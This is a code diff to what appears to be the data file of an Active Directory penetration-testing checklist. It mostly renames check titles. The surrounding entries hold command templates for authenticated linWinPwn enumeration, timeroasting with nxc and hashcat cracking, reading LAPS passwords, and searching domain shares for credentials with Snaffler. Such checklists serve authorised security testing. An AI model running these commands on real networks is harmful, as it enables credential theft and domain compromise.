+linWinPwn -t {{RHOST}} -d {{DOMAIN}}.{{ROOTDNS}} -u {{USERNAME}} -p {{PASSWORD}} --auto -o authenticated_linwinpwn_{{DOMAIN}}.txt`
+                    },
+                ]
+            },
         ]
     },
     {
         chapter: "5. AD status: valid credentials (edge cases)",
         checks: [
             {
-                title: "NTP - timeroasting (nxc)",
+                title: "timeroasting (nxc)",
                 description: "Get computer account hashes via MS-SNTP and crack weak ones offline.",
                 code: `# 1. Request NTP responses per computer RID and save the hashes
 nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast
@@ -791,7 +805,7 @@ hashcat -m 31300 timeroast.txt /usr/share/wordlists/rockyou.txt`,
         chapter: "6. AD status: shell on a domain-joined machine",
         checks: [
             {
-                title: "LAPS - Read LAPS passwords (LAPSToolkit)",
+                title: "Read LAPS passwords (LAPSToolkit)",
                 description: "Who can read LAPS passwords? Read them if you can.",
                 code: `# Reference: https://github.com/leoloobeek/LAPSToolkit/blob/master/LAPSToolkit.ps1
 
@@ -815,7 +829,7 @@ Get-LAPSComputers`,
                 // ]
             },
             {
-                title: "SMB - Find sensitive files on shares (Snaffler)",
+                title: "Find sensitive files on shares (Snaffler)",
                 description: "Find credentials and sensitive files on all domain shares.",
                 code: `# 1. Find interesting files on domain shares (log: snaffler.log)
 Snaffler.exe -s -d {{DOMAIN}}.{{ROOTDNS}} -o snaffler.log -v data`,
